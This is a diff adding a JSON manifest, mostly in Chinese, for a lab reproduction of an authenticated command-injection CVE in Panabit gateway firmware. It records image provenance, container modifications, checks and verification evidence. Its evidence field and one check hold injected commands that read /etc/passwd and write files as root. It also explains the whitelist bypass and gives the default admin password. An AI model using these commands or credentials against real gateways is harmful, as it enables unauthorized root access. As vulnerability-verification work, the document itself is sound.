@@ -1,0 +1,127 @@
+{
+  "schema": 1,
+  "software": "Panabit Smart Application Gateway (PanabitFREE TANG edition)",
+  "version": "TANGr7p5",
+  "images": [
+    {
+      "role": "firmware",
+      "tag": "panabit_tangr7p5_full:r7p5",
+      "digest": "sha256:25d5bb0ad20ca37fad239e2f0a122016c2e664f223c0fa7125724303981214a5",
+      "fidelity": "rootfs-userspace",
+      "firmware": {
+        "vendor": "Beijing Panabit Software Co., Ltd. (派网 Panabit)",
+        "product": "Panabit Smart Application Gateway — PanabitFREE TANGr7 Linux x86-64 (vendor live rootfs from the installer ISO + vendor Panabit payload; web management server /usr/panabit/bin/ipe_httpd executing admin/cgi-bin/system/*.sh CGIs)",
+        "version": "TANGr7p5 (etc/version: BUILDREL=\"TANG(七)r7p5\" BUILDDATE=\"2025-08-27 17:29:31\", PAVER=free, MACHINE=amd64)",
+        "filename": "PanabitFREE_TANGr7p5_20250827_Linux.iso",
+        "source": "Panabit 官方下载中心 https://download.panabit.com:9443/install.php （安装包页，PanabitFREE_TANGr7p5_20250827_Linux.iso, md5 3d01f889923cc2a2c1a44d6ead3fdf6e, size 48234496）；下载 URL https://download.panabit.com:9443/json/index.php?r=package&action=download_package&file_md5=3d01f889923cc2a2c1a44d6ead3fdf6e ，2026-12-23 取得，md5 与站点列表一致。ISO 内 /IMAGES/INITRD.IMG（40,527,060 字节, xz）与 /KERNEL/VMLINUZ_.119。",
+        "sha256": "d3094c11ba8fcae768f1ae948359a35189632ba0283dab1d6aa7706fec0e3247",
+        "rootfs_sha256": "21ff28fb56a3a7592546f75c7751203e8e57d42769f401021e7ce83e69eb3aac",
+        "extraction_tool": "自写 Python ISO9660 解析器（按 PVD/目录记录切出 /IMAGES/INITRD.IMG；该文件 sha256 = rootfs_sha256）+ Python lzma 解压得 339,434,496 字节 cpio newc（sha256 8607050f0493cfbe57777a6ca430ce3b31b38a42893c47f979cbb4491babdb31）+ 自写 newc 解包器（拒绝绝对路径与 .. 逃逸，跳过 232MB var/log/wtmp）；rootfs 内 /root/panabit.tgz（sha256 32653f79720ffac12cfacb193331b466f7d2048fa6a24f2eb1c65b0cf58d8f35）= 原厂 payload PanabitFREE_TANGr7p5_20250827_Linux3，用 tar 解包；按 ipeinstall 脚本的安装布局手工复刻到镜像（/usr/panabit、/usr/panaetc、/etc/PG.conf）。",
+        "requested_version": "TANGr7p10",
+        "fallback": true,
+        "fallback_reason": "公告与公开分析针对 TANGr7p10 (PanabitFREE_TANGr7p10_20260817_Linux3)。2026-12-23 探测 Panabit 官方下载中心（download.panabit.com:9443）：升级包首页仅列 PanabitFREE_TANGr8_20261204_Linux3.tar.gz 等 TANGr8 包与 TANGr7 FreeBSD 旧包；安装包页仅列 TANGr7p5 (20250827) ISO；?vertype=beta/all、?product=*、?release=all 等参数均未出现 TANGr7p10；升级包下载 API 只按 file_md5 取文件（无列表/搜索动作），无法取已下架文件。故回退到同分支（TANGr7）最新可得安装 ISO TANGr7p5 (2025-08-27)。其 admin/cgi-bin/system/ajax_terminal 与公开分析中 TANGr7p10 的代码逐行一致（deny=\"`;&$()\"、13 项白名单 ps/top/floweye/cut/grep/wc/sort/netstat/ipcs/dmesg/zpool/ikectl/ntmeye、前缀比较、eval ${eval_cmd}）。另下载最新 TANGr8 (PanabitFREE_TANGr8_20261204_Linux3.tar.gz, sha256 3755ae33a4931135294bdd9bc5491a7e9c1826e5345a4442528d5b1624169b1e) 对照：该 CGI 仍存在且同样可注入（白名单字段缺 cut/grep/dmesg 序号，仍被 awk length(array) 空槽/前缀比较绕过）。",
+        "restart": true,
+        "modifications": [
+          "未删改原厂 rootfs 与 payload 的文件内容、未裁包瘦身：镜像 rootfs = 原厂 ISO 内 INITRD.IMG 解出的完整 vendor live rootfs（Linux From Scratch 9.1，含 Panabit 自带 dropbear/htop/i2c-tools 等；100 MB）+ 原厂 payload PanabitFREE_TANGr7p5_20250827_Linux3 按 ipeinstall 布局装入 /usr/panabit、其 etc/* 装入 /usr/panaetc、/etc/PG.conf 按 ipeinstall 生成（PGPATH=/usr/panabit, UPDATE_INTERNAL=360, DATAPATH=/usr/panalog, PGETC=/usr/panaetc, ADMIN_PORT=eth0, ADMIN_IP=192.168.0.200, ADMIN_MASK=255.255.255.0, GATEWAY=192.168.0.1）；按 ipeinstall 自身行为删除 /usr/panabit/ipeinstall。",
+          "ipectrl 运行时才会生成的东西改为镜像内预置：/usr/ramdisk 为指向 /usr/panabit 的符号链接（真机为 tmpfs 拷贝自 /usr/panabit，内容相同；另在 /usr/panabit/PG.conf 放了 /etc/PG.conf 的副本，对应 ipectrl 的 cp -f /etc/PG.conf ${RAMDISK}/）；/usr/panaetc/httpd.conf 按 ipectrl 原样模板生成（ssl=1, user=root, max_age=1, maxchld=200, charset=gb2312, dir=/usr/ramdisk/admin, certfile=/usr/ramdisk/admin/admin.pem），仅 port 由 443 改为 18443（避免特权端口/宿主冲突）。",
+          "新增 /usr/panaetc/httpd-plain.conf：同一原厂 ipe_httpd 的第二个实例，ssl=0、port=18080，仅用于 firmware 验收检查的明文 HTTP 探针（firmware-verify 只发 http:// 探针）；主管理口仍是 ssl=1/18443 的原厂配置。",
+          "把原厂 /usr/panabit/app/webui/lib/admin.pem 复制为 /usr/panabit/admin/admin.pem（httpd.conf 的 certfile 指向该路径；真机由 ipectrl/appctrl 侧放置，payload 的 admin/ 下未直接带该文件）。",
+          "新增 /entrypoint.sh（PID1）：创建 ipectrl 在真机会创建的运行目录（/usr/panalog/{config,tmp,webtmp/web_download}、/usr/panaetc/{log,web}、/usr/panabit/{weblogin,tmp/weblogin,var}），初始化 /usr/panaetc/ifadmin.conf，然后启动原厂 /usr/panabit/bin/ipe_httpd 两个实例并守护（每 10s 统计 /proc/*/comm 中 ipe_httpd 实例数，<2 时重启）。",
+          "未运行原厂 /usr/panabit/bin/ipectrl（其 start 需要 root、hugepages 预留、panaos 内核模块、物理网卡、mount tmpfs/写 sysctl 等，容器内无内核模块与 CAP_SYS_ADMIN），只启动原厂 ipe_httpd（原厂管理面 web 服务，即 CVE 所在组件）；kernel/joskm*.ko 未加载。"
+        ]
+      },
+      "emulation": {
+        "mode": "native",
+        "arch": "x86_64 (amd64 — Panabit TANG Linux 平台的原始架构；原厂 ipe_httpd/esctool 等均为原生 x86-64 ELF，容器内直接原生执行，不需要 qemu 也不需要 binfmt)",
+        "limitations": [
+          "不是整机/内核级仿真：未加载 Panabit panaos 数据面内核模块（kernel/joskm*.ko）、无数据面网卡/流控引擎、无 license；本镜像只运行原厂用户态管理面 ipe_httpd 及其 CGI 脚本（正是 CVE-2026-158145 所在组件）。",
+          "未运行原厂 /usr/panabit/bin/ipectrl 启动流程（hugepages 预留、panaos 加载、网卡/路由配置、floweye 初始化、sysctl 调整等）；因此依赖 floweye 的功能（如登录 cookie 随机盐 floweye key getcookie2、流量/统计图表、license 等）会失败或回退，启动日志出现流控命令不可用提示（无害）。",
+          "真机 /usr/ramdisk 是 100MB tmpfs 并从 /usr/panabit 同步；本镜像用符号链接指向 /usr/panabit（内容一致，无 tmpfs 容量与易失性语义）。/usr/panalog 为容器可写层普通目录（真机为磁盘数据目录 / 可挂 tmpfs 日志盘）。",
+          "原厂 live rootfs 没有 /etc/shadow，口令哈希直接内联在 /etc/passwd（root:$6$...），与公开分析示例里读 /etc/shadow 的差异属固件本身差异。",
+          "内核/硬件相关功能（MTU/网卡、i2c 传感器、看门狗、硬件加密卡、sysctl）在容器内不可用；未启动 sshd/dropbear（原厂镜像含 dropbear 但未启用）。",
+          "容器默认用 docker run -P/-p 把 18443（TLS 管理口）与 18080（验收用明文实例）发布到宿主接口：该 Web 管理界面出厂口令弱（admin/panabit），仅可用于本地隔离实验，严禁暴露到公网或不可信网络。",
+          "原厂 ipe_httpd 只支持 TLS 管理口（ssl=1）；验收工具 firmware-verify 只能发明文 http:// 探针，因此本镜像额外用同一原厂 ipe_httpd 起了一个 ssl=0/18080 的实例用于 checks（见 firmware.modifications），管理面原厂配置（ssl=1/18443）未改。",
+          "实测发现原厂 ipe_httpd 在 TLS 下若请求头与请求体分两个 TLS 记录到达（Python http.client 的行为）会直接断连（curl/单次 sendall 正常）；PoC 因此使用单次写入的原始 socket HTTP 客户端。",
+          "固件版本为 TANGr7p5 (2025-08-27 安装 ISO) 而非公告的 TANGr7p10（已下架，见 firmware.fallback_reason）。"
+        ]
+      },
+      "checks": [
+        {
+          "name": "web-login-page",
+          "protocol": "http",
+          "port": 18080,
+          "path": "/login/login.cgi",
+          "method": "GET",
+          "expect_code": 200,
+          "expect_body": "paui-login"
+        },
+        {
+          "name": "ajax-terminal-session-gate",
+          "protocol": "http",
+          "port": 18080,
+          "path": "/cgi-bin/system/ajax_terminal",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+          },
+          "body": "action=runcmd&cmd=grep+-a+root+%2Fetc%2Fpasswd",
+          "expect_code": 302
+        },
+        {
+          "name": "mgmt-https-port",
+          "protocol": "tcp",
+          "port": 18443
+        }
+      ],
+      "tar_sha256": "65feecea4a7b2752b327386bf411ea8c57469ee489d3c426d4b161b0dc0647d4",
+      "tar_bytes": 118300672,
+      "verification": {
+        "ok": true,
+        "image_digest": "sha256:25d5bb0ad20ca37fad239e2f0a122016c2e664f223c0fa7125724303981214a5",
+        "verified_at": "2026-12-23T18:12:10Z",
+        "checks_total": 3,
+        "checks_passed": 3,
+        "results": [
+          {
+            "name": "web-login-page",
+            "ok": true,
+            "protocol": "http",
+            "port": 18080,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "ajax-terminal-session-gate",
+            "ok": true,
+            "protocol": "http",
+            "port": 18080,
+            "observed": "HTTP 302"
+          },
+          {
+            "name": "mgmt-https-port",
+            "ok": true,
+            "protocol": "tcp",
+            "port": 18443,
+            "observed": "tcp connect ok"
+          }
+        ],
+        "restart_ok": true
+      }
+    }
+  ],
+  "cves": [
+    {
+      "id": "CVE-2026-158145",
+      "verdict": "PASS",
+      "evidence": "authenticated POST /cgi-bin/system/ajax_terminal action=runcmd cmd='grep -a root /etc/passwd' -> root line of /etc/passwd returned in the HTTP body (root:$6$4dBxc/xBR.$4jvcc2fbvxTYhtwzaD6jXWz1QgyDEbA5kW3BqurDl); cmd='ps>/root/cve_158145_probe' wrote the file as root and read-back shows ipe_httpd; controls: no cookie -> HTTP 302, cmd='ps;id' -> INV_CMD!, cmd='cat /etc/passwd' -> empty body; ctrl_nocookie=True ctrl_deny=True ctrl_nonwhitelisted=True trigger_read=True trigger_root_write=True plain_trigger=True",
+      "verified_on": "sha256:25d5bb0ad20ca37fad239e2f0a122016c2e664f223c0fa7125724303981214a5",
+      "verified_at": "2026-12-23T18:12:24Z",
+      "nonce": "RV-1e9ede1b7e0769d69830501c",
+      "poc": "poc/cve-2026-158145.py",
+      "pcap": "evidence/CVE-2026-158145.pcap",
+      "pcap_sha256": "b38c679f3fb47e8107614cfacd3bd44fe7c30f2b71eae53183f4a244ad14ce26",
+      "pcap_packets": 400,
+      "title": "Panabit Smart Application Gateway TANGr7 admin/cgi-bin/system/ajax_terminal cmd 参数 OS 命令注入（已认证，ipe_httpd 以 root 执行 CGI）",
+      "report": "REPORT-CVE-2026-158145.md"
+    }
+  ]
+}
